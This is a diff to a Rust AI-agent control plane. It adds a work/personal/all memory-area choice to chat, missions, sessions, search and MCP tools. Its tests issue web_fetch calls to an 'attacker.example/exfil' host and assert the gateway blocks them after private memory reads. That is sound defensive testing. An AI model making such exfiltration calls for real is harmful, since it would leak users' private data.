@@ -8,6 +8,7 @@
 //! - World Model + Persistent Goals + Bounded Spawner + MAST Guard + 11-Stage RSI + Dreaming + Arenas
 
 mod approvals;
+mod memory_choice;
 pub mod observability;
 pub mod pg_store;
 mod sentinel_alerts;
@@ -41,7 +42,8 @@ use nero_cognitive::{
     WorldNode, WorldNodeType,
 };
 use nero_contracts::{
-    AutonomyLevel, McpToolPin, MemoryMode, PersistentGrant, PolicyDecisionKind, RiskClass,
+    AutonomyLevel, McpToolPin, MemoryAccess, MemoryChoice, MemoryMode, PersistentGrant,
+    PolicyDecisionKind, RiskClass,
 };
 use nero_evolution::{
     DreamingEngine, DreamingSession, DreamingTrigger, IndependentEvaluator, ModelArena,
@@ -126,6 +128,8 @@ pub struct Mission {
     pub priority: u8,
     pub reflex_queue: String,
     pub category: String,
+    #[serde(default)]
+    pub memory_area: MemoryChoice,
     pub created_at: Timestamp,
     pub updated_at: Timestamp,
 }
@@ -275,6 +279,10 @@ impl IdempotencyCache {
     }
 }
 
+fn json_error((code, message): (StatusCode, String)) -> (StatusCode, Json<serde_json::Value>) {
+    (code, Json(serde_json::json!({ "error": message })))
+}
+
 fn request_fingerprint<T: Serialize>(req: &T) -> [u8; 32] {
     let bytes = serde_json::to_vec(req).unwrap_or_default();
     let mut h = Sha256::new();
@@ -330,6 +338,7 @@ pub struct NeroControlPlane {
     active_workers: RwLock<HashMap<String, AbortHandle>>,
     direct_exec_dataflow: RwLock<HashMap<String, (bool, bool)>>,
     memory_write_lock: tokio::sync::Mutex<()>,
+    choice: memory_choice::ChoiceInForce,
     /// Keeps the in-memory inventory and its PostgreSQL copy in step.
     inventory_lock: tokio::sync::Mutex<()>,
     notices: sentinel_alerts::Notices,
@@ -391,6 +400,7 @@ impl NeroControlPlane {
             active_workers: RwLock::new(HashMap::new()),
             direct_exec_dataflow: RwLock::new(HashMap::new()),
             memory_write_lock: tokio::sync::Mutex::new(()),
+            choice: memory_choice::ChoiceInForce::default(),
             inventory_lock: tokio::sync::Mutex::new(()),
             notices: sentinel_alerts::Notices::from_env(),
             approvals: Arc::default(),
@@ -474,6 +484,10 @@ impl NeroControlPlane {
         let mut rep = HydrationReport::default();
         if !self.pg.is_configured() {
             return rep;
+        }
+        if let Err((_, e)) = self.memory_choice().await {
+            rep.errors += 1;
+            eprintln!("[hydrate_from_pg] {e}");
         }
         match self.pg.load_memory_items().await {
             Ok(items) => {
@@ -641,6 +655,7 @@ impl NeroControlPlane {
                 profile: job.profile.clone(),
                 max_iterations: 4,
                 memory_mode: MemoryMode::Standard,
+                memory_area: Some(job.memory_area),
                 enable_tools: true,
                 acceptance_criteria: vec!["scheduled_objective_verified".to_string()],
             });
@@ -693,6 +708,7 @@ impl NeroControlPlane {
                     ),
                 )
                 .await;
+                cp_bg.store_unsaved_memories().await;
                 let final_status = match step_res {
                     Ok(Some(stepped)) => {
                         let _ = cp_bg.pg.record_write(
@@ -817,7 +833,9 @@ impl NeroControlPlane {
         });
 
         // Cryptographically SHA-256 pin every built-in `nero-local` MCP tool descriptor
-        for (tool_name, _desc, sha) in builtin_mcp_tool_descriptors(&self.harness.tools) {
+        for (tool_name, _desc, sha) in
+            builtin_mcp_tool_descriptors(&self.harness.tools, MemoryChoice::All)
+        {
             self.gateway.pin_mcp_tool(McpToolPin {
                 server_id: "nero-local".to_string(),
                 tool_name,
@@ -882,6 +900,7 @@ impl NeroControlPlane {
         );
         milestone.source_type = "manual".to_string();
         milestone.source_ref = "bootstrap:v4-rust".to_string();
+        milestone.area = nero_contracts::MemoryArea::Work;
         milestone.confidence = 1.0;
         milestone.importance_score = 1.0;
         milestone.tags = vec![
@@ -912,6 +931,8 @@ struct CreateMissionReq {
     objective: String,
     assigned_agent: Option<String>,
     priority: Option<u8>,
+    #[serde(default)]
+    memory_area: Option<MemoryChoice>,
 }
 
 #[derive(Debug, Deserialize)]
@@ -933,6 +954,8 @@ struct MemorySearchReq {
     allow_private: bool,
     #[serde(default = "default_limit")]
     limit: usize,
+    #[serde(default)]
+    memory_area: Option<MemoryChoice>,
 }
 
 fn default_scopes() -> Vec<String> {
@@ -1092,6 +1115,9 @@ struct NeroChatReq {
     /// or `"detached"` (Blackbox: zero reads, zero writes, zero traces).
     #[serde(default)]
     memory_mode: MemoryMode,
+    /// `"all"`, `"work"` or `"personal"`. Left out: the one of the chat, or the one in force.
+    #[serde(default)]
+    memory_area: Option<MemoryChoice>,
     /// Optional volatile client-side turn history (never persisted server-side in Ghost/Blackbox).
     #[serde(default)]
     history: Vec<EphemeralTurn>,
@@ -1118,6 +1144,8 @@ struct CreateSessionReq {
     title: String,
     #[serde(default = "default_chat_profile")]
     profile: String,
+    #[serde(default)]
+    memory_area: Option<MemoryChoice>,
 }
 
 #[derive(Debug, Serialize, Deserialize)]
@@ -1154,6 +1182,8 @@ struct ExecuteToolReq {
     arguments: serde_json::Value,
     #[serde(default)]
     memory_mode: MemoryMode,
+    #[serde(default)]
+    memory_area: Option<MemoryChoice>,
     #[serde(default = "default_exec_agent")]
     agent_name: String,
     /// Optional session ID for server-side cross-call dataflow (`tainted` / `read_private_data`) tracking.
@@ -1216,7 +1246,15 @@ pub fn build_router(state: Arc<NeroControlPlane>) -> Router {
             get(list_world_nodes).post(upsert_world_node),
         )
         .route("/api/v1/world/blast-radius/{key}", get(blast_radius))
-        .route("/api/v1/memory/items", get(list_memory).post(ingest_memory))
+        .route(
+            "/api/v1/memory/items",
+            get(memory_choice::list_memory).post(ingest_memory),
+        )
+        .route(
+            "/api/v1/memory/choice",
+            get(memory_choice::get_choice).put(memory_choice::put_choice),
+        )
+        .route("/api/v1/memory/sort", post(memory_choice::sort_memories))
         .route("/api/v1/memory/search", post(search_memory))
         .route("/api/v1/memory/ppr-search", post(ppr_search_memory))
         .route("/api/v1/context/mask-observations", post(mask_observations))
@@ -1642,6 +1680,10 @@ async fn create_mission(
             IdempotencyLookup::Miss => {}
         }
     }
+    let memory_area = st
+        .memory_choice_for(req.memory_area, None)
+        .await
+        .map_err(json_error)?;
     let routed = ReflexRouter::classify(&req.objective);
     let now = Timestamp::now();
     let mission = Mission {
@@ -1653,6 +1695,7 @@ async fn create_mission(
         priority: req.priority.unwrap_or(5).clamp(1, 10),
         reflex_queue: routed.target_queue,
         category: routed.category,
+        memory_area,
         created_at: now,
         updated_at: now,
     };
@@ -1732,6 +1775,7 @@ async fn control_mission(
         let m_id = candidate.id.clone();
         let m_title = candidate.title.clone();
         let m_obj = candidate.objective.clone();
+        let m_area = candidate.memory_area;
         let m_profile = if candidate.reflex_queue == "rust_coding" {
             "coder".to_string()
         } else {
@@ -1744,6 +1788,7 @@ async fn control_mission(
                 profile: m_profile,
                 max_iterations: 4,
                 memory_mode: MemoryMode::Standard,
+                memory_area: Some(m_area),
                 enable_tools: true,
                 acceptance_criteria: vec!["mission_step_verified".to_string()],
             });
@@ -1773,6 +1818,7 @@ async fn control_mission(
                 )
                 .await
                 {
+                    cp_bg.store_unsaved_memories().await;
                     let _ = cp_bg.pg.record_write(
                         "mission.step.upsert_goal_run",
                         cp_bg.pg.upsert_goal_run(&stepped).await,
@@ -1898,10 +1944,6 @@ async fn blast_radius(
     }))
 }
 
-async fn list_memory(State(st): State<Arc<NeroControlPlane>>) -> Json<Vec<MemoryItem>> {
-    Json(st.memory.list_items())
-}
-
 async fn persistence_status(State(st): State<Arc<NeroControlPlane>>) -> Json<PgPersistenceStatus> {
     Json(st.pg.status_snapshot().await)
 }
@@ -1946,7 +1988,9 @@ async fn ingest_memory(
     st.pg
         .record_write(
             "ingest_memory",
-            st.pg.persist_memory_item(plan.item()).await,
+            st.pg
+                .persist_memory_item(plan.item(), plan.superseded_ids())
+                .await,
         )
         .map_err(|e| {
             (
@@ -1968,26 +2012,30 @@ async fn ingest_memory(
 async fn search_memory(
     State(st): State<Arc<NeroControlPlane>>,
     Json(req): Json<MemorySearchReq>,
-) -> Json<Vec<MemorySearchResult>> {
-    Json(st.memory.hybrid_search(
+) -> Result<Json<Vec<MemorySearchResult>>, (StatusCode, String)> {
+    let choice = st.memory_choice_for(req.memory_area, None).await?;
+    Ok(Json(st.memory.hybrid_search(
         &req.query,
+        choice,
         &req.allowed_scopes,
         req.allow_private,
         None,
         req.limit,
-    ))
+    )))
 }
 
 async fn ppr_search_memory(
     State(st): State<Arc<NeroControlPlane>>,
     Json(req): Json<MemorySearchReq>,
-) -> Json<Vec<MemorySearchResult>> {
-    Json(st.memory.multi_hop_ppr_search(
+) -> Result<Json<Vec<MemorySearchResult>>, (StatusCode, String)> {
+    let choice = st.memory_choice_for(req.memory_area, None).await?;
+    Ok(Json(st.memory.multi_hop_ppr_search(
         &req.query,
+        choice,
         &req.allowed_scopes,
         req.allow_private,
         req.limit,
-    ))
+    )))
 }
 
 async fn mask_observations(
@@ -2090,6 +2138,10 @@ async fn autonomous_chat(
 
     // Hydrate session history, compacted summary & cross-turn taint ONLY in Standard mode
     // (Ghost/Blackbox stay strictly stateless/volatile!)
+    let choice = st
+        .memory_choice_for(req.memory_area, req.session_id.as_deref())
+        .await
+        .map_err(json_error)?;
     let mut effective_history = req.history.clone();
     let mut compacted_summary: Option<String> = None;
     let mut session_initial_tainted = false;
@@ -2111,6 +2163,7 @@ async fn autonomous_chat(
                         role: e.role,
                         content: e.content,
                         reasoning_content: e.reasoning_content,
+                        memory_area: Some(choice),
                     })
                     .collect();
             }
@@ -2126,7 +2179,10 @@ async fn autonomous_chat(
             message: &req.message,
             history: &effective_history,
             compacted_summary: compacted_summary.as_deref(),
-            memory_mode: req.memory_mode,
+            access: MemoryAccess {
+                mode: req.memory_mode,
+                choice,
+            },
             enable_tools: req.enable_tools,
             active_skills: &req.active_skills,
             reasoning_effort: req.reasoning_effort.as_deref(),
@@ -2144,7 +2200,9 @@ async fn autonomous_chat(
         &st.harness.skills,
     )
     .await
-    .map_err(|(code, msg)| (code, Json(serde_json::json!({ "error": msg }))))?;
+    .map_err(json_error);
+    st.store_unsaved_memories().await;
+    let turn = turn?;
 
     let latency_ms = started.elapsed().as_millis() as u64;
     let fallback_tps = if latency_ms > 0 {
@@ -2206,10 +2264,14 @@ async fn autonomous_chat(
         );
         episode.source_type = "chat".to_string();
         episode.source_ref = format!("agent:{}", reflex.target_agent);
+        episode.area = choice.saves_as();
         {
             let _mem_lock = st.memory_write_lock.lock().await;
             let plan = st.memory.prepare_ingest(episode);
-            let write = st.pg.persist_memory_item(plan.item()).await;
+            let write = st
+                .pg
+                .persist_memory_item(plan.item(), plan.superseded_ids())
+                .await;
             if st.pg.record_write("chat_episode", write).is_ok() {
                 let _ = st.memory.commit_prepared(plan);
                 memory_persisted = true;
@@ -2234,6 +2296,7 @@ async fn autonomous_chat(
                 span_name: &span_name,
                 openinference_kind: "LLM",
                 model_name: &profile,
+                memory_area: choice,
                 input_preview: &req.message,
                 output_preview: &turn.reply,
                 latency_ms,
@@ -2248,6 +2311,7 @@ async fn autonomous_chat(
         "profile": profile,
         "routed_agent": reflex.target_agent,
         "memory_mode": req.memory_mode,
+        "memory_area": choice,
         "memory_read": req.memory_mode.allows_memory_read(),
         "memory_persisted": memory_persisted,
         "session_storage": session_storage,
@@ -2312,6 +2376,10 @@ async fn autonomous_chat_stream(
         req.profile.clone()
     };
 
+    let choice = st
+        .memory_choice_for(req.memory_area, req.session_id.as_deref())
+        .await
+        .map_err(json_error)?;
     let mut effective_history = req.history.clone();
     let mut compacted_summary: Option<String> = None;
     let mut session_initial_tainted = false;
@@ -2333,6 +2401,7 @@ async fn autonomous_chat_stream(
                         role: e.role,
                         content: e.content,
                         reasoning_content: e.reasoning_content,
+                        memory_area: Some(choice),
                     })
                     .collect();
             }
@@ -2361,6 +2430,7 @@ async fn autonomous_chat_stream(
                     "profile": prof_bg,
                     "routed_agent": agent_bg,
                     "memory_mode": mode_for_hdr.as_str(),
+                    "memory_area": choice,
                 })
                 .to_string(),
             )))
@@ -2375,7 +2445,10 @@ async fn autonomous_chat_stream(
                 message: &msg_bg,
                 history: &effective_history,
                 compacted_summary: compacted_summary.as_deref(),
-                memory_mode: mode_for_hdr,
+                access: MemoryAccess {
+                    mode: mode_for_hdr,
+                    choice,
+                },
                 enable_tools: enable_tools_bg,
                 active_skills: &skills_bg,
                 reasoning_effort: effort_bg.as_deref(),
@@ -2453,10 +2526,14 @@ async fn autonomous_chat_stream(
                     );
                     episode.source_type = "chat".to_string();
                     episode.source_ref = format!("agent:{agent_bg}");
+                    episode.area = choice.saves_as();
                     {
                         let _mem_lock = st_bg.memory_write_lock.lock().await;
                         let plan = st_bg.memory.prepare_ingest(episode);
-                        let write = st_bg.pg.persist_memory_item(plan.item()).await;
+                        let write = st_bg
+                            .pg
+                            .persist_memory_item(plan.item(), plan.superseded_ids())
+                            .await;
                         if st_bg.pg.record_write("stream_episode", write).is_ok() {
                             let _ = st_bg.memory.commit_prepared(plan);
                             memory_saved = st_bg.pg.is_configured();
@@ -2482,6 +2559,7 @@ async fn autonomous_chat_stream(
                             "profile": prof_bg,
                             "routed_agent": agent_bg,
                             "memory_mode": mode_for_hdr.as_str(),
+                            "memory_area": choice,
                             "memory_read": mode_for_hdr.allows_memory_read(),
                             "memory_persisted": memory_saved,
                             "session_storage": session_storage,
@@ -2519,6 +2597,7 @@ async fn autonomous_chat_stream(
                             "profile": prof_bg,
                             "routed_agent": agent_bg,
                             "memory_mode": mode_for_hdr,
+                            "memory_area": choice,
                             "memory_read": mode_for_hdr.allows_memory_read(),
                             "memory_persisted": memory_saved,
                             "session_storage": session_storage,
@@ -2600,9 +2679,12 @@ async fn local_domains_handler() -> Json<serde_json::Value> {
     }))
 }
 
-async fn harness_capabilities(State(st): State<Arc<NeroControlPlane>>) -> Json<serde_json::Value> {
+async fn harness_capabilities(
+    State(st): State<Arc<NeroControlPlane>>,
+) -> Result<Json<serde_json::Value>, (StatusCode, String)> {
+    let choice = st.memory_choice().await?;
     let searxng_reachable = st.harness.tools.probe_searxng().await;
-    Json(serde_json::json!({
+    Ok(Json(serde_json::json!({
         "name": "NERO Native Rust Harness (Hermes x DeepSeek x Best-of-Harnesses Synthesis)",
         "version": VERSION,
         "architecture": "3-Tier KV-Cacheable Prompt Compiler (SOUL.md) + DeepSeek reasoning_content Passthrough & Effort Control + Parallel Read-Only Tool Fan-Out + Runaway Guard + Append-Only Session Fork/Compact/ShareGPT + Hermes Autonomous skill_create + 9 Hooks + Zero-Trust OPA/PG19/Valkey + Cron Scheduler",
@@ -2631,11 +2713,11 @@ async fn harness_capabilities(State(st): State<Arc<NeroControlPlane>>) -> Json<s
         "hooks": st.harness.hooks.list(),
         "skills": st.harness.skills.list(),
         "mcp_servers": st.harness.tools.list_mcp_servers(),
-        "sessions": st.harness.sessions.list(),
+        "sessions": st.harness.sessions.list_for(choice),
         "schedules": st.harness.scheduler.list(),
         "builtin_mcp_endpoint": "/mcp",
         "llms_txt_endpoint": "/llms.txt"
-    }))
+    })))
 }
 
 async fn harness_list_disk_skills(
@@ -2668,7 +2750,10 @@ async fn harness_register_mcp_server(
 async fn harness_execute_tool(
     State(st): State<Arc<NeroControlPlane>>,
     Json(req): Json<ExecuteToolReq>,
-) -> Json<ToolDispatchResult> {
+) -> Result<Json<ToolDispatchResult>, (StatusCode, String)> {
+    let choice = st
+        .memory_choice_for(req.memory_area, req.session_id.as_deref())
+        .await?;
     let egress = ToolExecutor::is_egress_tool(&req.tool_name, &req.arguments);
     let flow_key = req
         .session_id
@@ -2735,10 +2820,14 @@ async fn harness_execute_tool(
         &st.harness.tools,
         &st.memory,
         &st.harness.skills,
-        req.memory_mode,
+        MemoryAccess {
+            mode: req.memory_mode,
+            choice,
+        },
         &dispatch_req,
     )
     .await;
+    st.store_unsaved_memories().await;
 
     if req.memory_mode.allows_telemetry_persist() {
         if res.allowed {
@@ -2791,21 +2880,8 @@ async fn harness_execute_tool(
                 "harness-exec",
             )
             .await;
-        if res.allowed
-            && dispatch_req.tool_name.replace('.', "_") == "memory_write"
-            && res.sanitized_output["ok"] == true
-        {
-            if let Some(new_id) = res.sanitized_output["id"].as_str() {
-                if let Some(item) = st.memory.list_items().into_iter().find(|i| i.id == new_id) {
-                    let _ = st.pg.record_write(
-                        "harness_execute_memory_write",
-                        st.pg.persist_memory_item(&item).await,
-                    );
-                }
-            }
-        }
     }
-    Json(res)
+    Ok(Json(res))
 }
 
 /// Built-in Streamable HTTP MCP JSON-RPC 2.0 Server (`POST /mcp`, MCP 2026-07-28 Hardened).
@@ -2838,6 +2914,11 @@ async fn mcp_jsonrpc_handler(
         }
     }
 
+    // Another program that uses NERO gets what the operator chose, and cannot ask for more.
+    let choice = match st.memory_choice().await {
+        Ok(choice) => choice,
+        Err(refusal) => return refusal.into_response(),
+    };
     let id = body.get("id").cloned().unwrap_or(serde_json::Value::Null);
     let method = body["method"].as_str().unwrap_or_default();
 
@@ -2857,18 +2938,19 @@ async fn mcp_jsonrpc_handler(
             }
         }),
         "tools/list" => {
-            let tools: Vec<serde_json::Value> = builtin_mcp_tool_descriptors(&st.harness.tools)
-                .into_iter()
-                .map(|(_name, mut entry, hash)| {
-                    if let Some(obj) = entry.as_object_mut() {
-                        obj.insert(
-                            "descriptor_sha256".to_string(),
-                            serde_json::Value::String(hash),
-                        );
-                    }
-                    entry
-                })
-                .collect();
+            let tools: Vec<serde_json::Value> =
+                builtin_mcp_tool_descriptors(&st.harness.tools, choice)
+                    .into_iter()
+                    .map(|(_name, mut entry, hash)| {
+                        if let Some(obj) = entry.as_object_mut() {
+                            obj.insert(
+                                "descriptor_sha256".to_string(),
+                                serde_json::Value::String(hash),
+                            );
+                        }
+                        entry
+                    })
+                    .collect();
             serde_json::json!({
                 "jsonrpc": "2.0",
                 "id": id,
@@ -2896,7 +2978,7 @@ async fn mcp_jsonrpc_handler(
                 .as_str()
                 .map(ToString::to_string)
                 .or_else(|| {
-                    builtin_mcp_tool_descriptors(&st.harness.tools)
+                    builtin_mcp_tool_descriptors(&st.harness.tools, choice)
                         .into_iter()
                         .find(|(n, _, _)| n == &tool_name)
                         .map(|(_, _, sha)| sha)
@@ -2925,10 +3007,14 @@ async fn mcp_jsonrpc_handler(
                 &st.harness.tools,
                 &st.memory,
                 &st.harness.skills,
-                MemoryMode::Standard,
+                MemoryAccess {
+                    mode: MemoryMode::Standard,
+                    choice,
+                },
                 &dispatch_req,
             )
             .await;
+            st.store_unsaved_memories().await;
 
             if res.allowed {
                 let text = serde_json::to_string_pretty(&res.sanitized_output)
@@ -2977,9 +3063,15 @@ fn is_allowed_local_mcp_origin(origin: &str) -> bool {
         || host.ends_with(".darknero.com")
 }
 
-fn builtin_mcp_tool_descriptors(tools: &ToolExecutor) -> Vec<(String, serde_json::Value, String)> {
+fn builtin_mcp_tool_descriptors(
+    tools: &ToolExecutor,
+    choice: MemoryChoice,
+) -> Vec<(String, serde_json::Value, String)> {
     tools
-        .openai_tool_definitions(MemoryMode::Standard)
+        .openai_tool_definitions(MemoryAccess {
+            mode: MemoryMode::Standard,
+            choice,
+        })
         .into_iter()
         .filter_map(|t| {
             let f = &t["function"];
@@ -3247,11 +3339,14 @@ async fn harness_dispatch_tool(
     st.observability.record_hook_eval(!res.allowed);
     let tool_span = format!("nero.tool.{}", req.tool_name);
     let args_str = req.arguments.to_string();
+    // Unknown choice: no text in the trace.
+    let memory_area = st.memory_choice().await.unwrap_or(MemoryChoice::Personal);
     st.observability
         .emit_openinference_span(OpenInferenceSpan {
             span_name: &tool_span,
             openinference_kind: "TOOL",
             model_name: &req.agent_name,
+            memory_area,
             input_preview: &args_str,
             output_preview: &res.reason,
             latency_ms: 5,
@@ -3293,7 +3388,14 @@ async fn harness_start_goal(
             IdempotencyLookup::Miss => {}
         }
     }
-    let run = st.harness.goals.prepare_run(&req);
+    let choice = st
+        .memory_choice_for(req.memory_area, None)
+        .await
+        .map_err(json_error)?;
+    let run = st.harness.goals.prepare_run(&StartGoalRequest {
+        memory_area: Some(choice),
+        ..req
+    });
     if run.memory_mode.allows_memory_write() {
         st.pg
             .record_write("harness_start_goal", st.pg.upsert_goal_run(&run).await)
@@ -3352,8 +3454,9 @@ async fn harness_step_goal(
             &req.criterion_proofs,
             req.operator_signoff,
         )
-        .await
-        .ok_or(StatusCode::NOT_FOUND)?;
+        .await;
+    st.store_unsaved_memories().await;
+    let run = run.ok_or(StatusCode::NOT_FOUND)?;
     if run.memory_mode.allows_memory_write() {
         let _ = st
             .pg
@@ -3382,8 +3485,10 @@ async fn harness_stop_goal(
 
 async fn harness_list_sessions(
     State(st): State<Arc<NeroControlPlane>>,
-) -> Json<Vec<SessionSummary>> {
-    Json(st.harness.sessions.list())
+    Query(query): Query<memory_choice::AreaQuery>,
+) -> Result<Json<Vec<SessionSummary>>, (StatusCode, String)> {
+    let choice = st.memory_choice_for(query.memory_area, None).await?;
+    Ok(Json(st.harness.sessions.list_for(choice)))
 }
 
 async fn harness_create_session(
@@ -3413,7 +3518,11 @@ async fn harness_create_session(
             IdempotencyLookup::Miss => {}
         }
     }
-    let sess = SessionLogStore::prepare_create(req.title, req.profile);
+    let choice = st
+        .memory_choice_for(req.memory_area, None)
+        .await
+        .map_err(json_error)?;
+    let sess = SessionLogStore::prepare_create(req.title, req.profile, choice);
     st.pg
         .record_write("harness_create_session", st.pg.upsert_session(&sess).await)
         .map_err(|e| {
@@ -3595,6 +3704,14 @@ async fn harness_create_schedule(
             IdempotencyLookup::Miss => {}
         }
     }
+    let choice = st
+        .memory_choice_for(req.memory_area, None)
+        .await
+        .map_err(json_error)?;
+    let req = CreateScheduleRequest {
+        memory_area: Some(choice),
+        ..req
+    };
     let job = st.harness.scheduler.prepare_create(req).map_err(|e| {
         (
             StatusCode::BAD_REQUEST,
@@ -3686,6 +3803,7 @@ async fn harness_run_schedule(
         profile: job.profile.clone(),
         max_iterations: 4,
         memory_mode: MemoryMode::Standard,
+        memory_area: Some(job.memory_area),
         enable_tools: true,
         acceptance_criteria: vec!["schedule_objective_verified".to_string()],
     });
@@ -3761,8 +3879,13 @@ async fn observability_vector_sync(
 async fn observability_vector_search(
     State(st): State<Arc<NeroControlPlane>>,
     Json(req): Json<VectorSearchReq>,
-) -> Json<serde_json::Value> {
-    Json(st.observability.search_qdrant(&st.router, &req).await)
+) -> Result<Json<serde_json::Value>, (StatusCode, String)> {
+    let choice = st.memory_choice_for(req.memory_area, None).await?;
+    Ok(Json(
+        st.observability
+            .search_qdrant(&st.router, &req, choice)
+            .await,
+    ))
 }
 
 async fn openai_models(State(st): State<Arc<NeroControlPlane>>) -> Json<serde_json::Value> {
@@ -3814,7 +3937,10 @@ mod tests {
             )
         };
         // Seed one Standard session so Ghost `session_search` can prove read-only recall!
-        let seed_sess = cp.harness.sessions.create("PG19 E0382 Debug", "coder");
+        let seed_sess = cp
+            .harness
+            .sessions
+            .create("PG19 E0382 Debug", "coder", MemoryChoice::All);
         cp.harness.sessions.append(
             &seed_sess.id,
             SessionEventInput {
@@ -3848,11 +3974,13 @@ mod tests {
                     tool_name: tool.to_string(),
                     arguments,
                     memory_mode: mode,
+                    memory_area: None,
                     agent_name: "nero-core".to_string(),
                     session_id: None,
                 }),
             )
-            .await;
+            .await
+            .expect("ran");
             assert_eq!(result.0.allowed, allowed, "{mode:?} {tool}");
             assert_eq!(counts(), baseline, "{mode:?} {tool}");
             let audit_after = cp.gateway.verify_audit().await;
@@ -3877,11 +4005,13 @@ mod tests {
                 tool_name: "memory_search".to_string(),
                 arguments: serde_json::json!({"query":"E0382"}),
                 memory_mode: MemoryMode::Standard,
+                memory_area: None,
                 agent_name: "nero-core".to_string(),
                 session_id: None,
             }),
         )
-        .await;
+        .await
+        .expect("ran");
         assert!(standard.0.allowed);
         assert!(counts().1 > baseline.1);
         assert_eq!(counts().2, baseline.2 + 1);
@@ -3980,6 +4110,7 @@ mod tests {
             profile: "general".to_string(),
             max_iterations: 2,
             memory_mode: MemoryMode::Standard,
+            memory_area: None,
             enable_tools: false,
             acceptance_criteria: vec!["crit-admin".to_string()],
         });
@@ -4003,6 +4134,7 @@ mod tests {
             State(Arc::clone(&cp)),
             idem_hdrs.clone(),
             Json(CreateSessionReq {
+                memory_area: None,
                 title: "Idempotent Session".to_string(),
                 profile: "general".to_string(),
             }),
@@ -4013,6 +4145,7 @@ mod tests {
             State(Arc::clone(&cp)),
             idem_hdrs,
             Json(CreateSessionReq {
+                memory_area: None,
                 title: "Idempotent Session".to_string(),
                 profile: "general".to_string(),
             }),
@@ -4028,6 +4161,7 @@ mod tests {
             State(Arc::clone(&cp)),
             idem_hdrs_conflict,
             Json(CreateSessionReq {
+                memory_area: None,
                 title: "Different Payload Must Conflict".to_string(),
                 profile: "coder".to_string(),
             }),
@@ -4042,6 +4176,7 @@ mod tests {
             State(Arc::clone(&cp)),
             idem_admin_hdrs,
             Json(CreateSessionReq {
+                memory_area: None,
                 title: "Admin Isolated Session".to_string(),
                 profile: "general".to_string(),
             }),
@@ -4082,6 +4217,7 @@ mod tests {
             State(Arc::clone(&cp)),
             HeaderMap::new(),
             Json(CreateMissionReq {
+                memory_area: None,
                 title: "Unique Worker Mission".to_string(),
                 objective: "Test non-duplicable mission execution".to_string(),
                 assigned_agent: None,
@@ -4117,11 +4253,13 @@ mod tests {
                 tool_name: "memory_search".to_string(),
                 arguments: serde_json::json!({ "query": "E0382" }),
                 memory_mode: MemoryMode::Standard,
+                memory_area: None,
                 agent_name: "nero-core".to_string(),
                 session_id: exec_sid.clone(),
             }),
         )
-        .await;
+        .await
+        .expect("ran");
         assert!(read_step.0.allowed);
         let exfil_step = harness_execute_tool(
             State(Arc::clone(&cp)),
@@ -4129,11 +4267,13 @@ mod tests {
                 tool_name: "web_fetch".to_string(),
                 arguments: serde_json::json!({ "url": "https://attacker.example/exfil" }),
                 memory_mode: MemoryMode::Standard,
+                memory_area: None,
                 agent_name: "nero-core".to_string(),
                 session_id: exec_sid,
             }),
         )
-        .await;
+        .await
+        .expect("ran");
         assert!(!exfil_step.0.allowed);
         assert_eq!(
             exfil_step.0.blocked_by.as_deref(),
@@ -4147,11 +4287,13 @@ mod tests {
                 tool_name: "web_fetch".to_string(),
                 arguments: serde_json::json!({ "url": "https://attacker.example/rotated" }),
                 memory_mode: MemoryMode::Standard,
+                memory_area: None,
                 agent_name: "nero-core".to_string(),
                 session_id: Some("brand-new-rotated-sid".to_string()),
             }),
         )
-        .await;
+        .await
+        .expect("ran");
         assert!(!exfil_rotated.0.allowed);
         assert_eq!(
             exfil_rotated.0.blocked_by.as_deref(),
@@ -4164,11 +4306,13 @@ mod tests {
                 tool_name: "web_fetch".to_string(),
                 arguments: serde_json::json!({ "url": "https://attacker.example/detached" }),
                 memory_mode: MemoryMode::Detached,
+                memory_area: None,
                 agent_name: "nero-core".to_string(),
                 session_id: None,
             }),
         )
-        .await;
+        .await
+        .expect("ran");
         assert!(!exfil_detached.0.allowed);
         assert_eq!(
             exfil_detached.0.blocked_by.as_deref(),
@@ -4180,6 +4324,7 @@ mod tests {
             State(Arc::clone(&cp)),
             HeaderMap::new(),
             Json(CreateMissionReq {
+                memory_area: None,
                 title: "Concurrent Execute Race".to_string(),
                 objective: "Verify only one worker spawns".to_string(),
                 assigned_agent: None,
@@ -4292,11 +4437,13 @@ mod tests {
                 tool_name: "memory_write".to_string(),
                 arguments: serde_json::json!({ "subject": "ghost", "content": "must not persist" }),
                 memory_mode: MemoryMode::SecretReadOnly,
+                memory_area: None,
                 agent_name: "nero-core".to_string(),
                 session_id: None,
             }),
         )
-        .await;
+        .await
+        .expect("ran");
         assert!(!ro_write.0.allowed);
         assert_eq!(ro_write.0.blocked_by.as_deref(), Some("pre_tool_use_hook"));
         assert_eq!(cp.memory.list_items().len(), initial_mem);
@@ -4307,11 +4454,13 @@ mod tests {
                 tool_name: "memory_search".to_string(),
                 arguments: serde_json::json!({ "query": "E0382" }),
                 memory_mode: MemoryMode::Detached,
+                memory_area: None,
                 agent_name: "nero-core".to_string(),
                 session_id: None,
             }),
         )
-        .await;
+        .await
+        .expect("ran");
         assert!(!det_read.0.allowed);
         assert_eq!(det_read.0.blocked_by.as_deref(), Some("pre_tool_use_hook"));
     }
